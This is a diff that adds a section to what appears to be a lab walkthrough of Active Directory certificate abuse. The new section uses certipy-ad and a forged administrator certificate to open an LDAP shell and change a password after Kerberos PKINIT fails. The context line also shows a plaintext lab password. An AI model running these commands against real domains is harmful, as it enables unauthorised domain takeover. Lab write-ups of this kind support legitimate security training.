@@ -408,3 +408,20 @@ certipy-ad req -u 'sam.h' -p '0xB1rdWasHere!' -dc-ip 10.0.31.224 -ca Shadowgate-
 ```
 <img width="1603" height="307" alt="image" src="https://github.com/user-attachments/assets/0a8a1843-0d17-44eb-9ec2-56d6c61bd5b9" />
 
+-----------------
+
+### ALT bypass for KDC_ERR_PADATA_TYPE_NOSUPP(KDC has no support for padata type)
+
+--------------------
+
+- Use ldap shell-:
+
+```bash
+certipy-ad auth -ldap-shell -pfx administrator_cb5abddb-d5c2-46b3-9771-e2fb0ef477f6.pfx -dc-ip 10.0.31.224  -ldap-scheme ldap
+```
+- Change password-:
+
+<img width="1377" height="416" alt="image" src="https://github.com/user-attachments/assets/082b325e-b71f-435b-831a-ca0130ca6ea4" />
+
+
+------------------
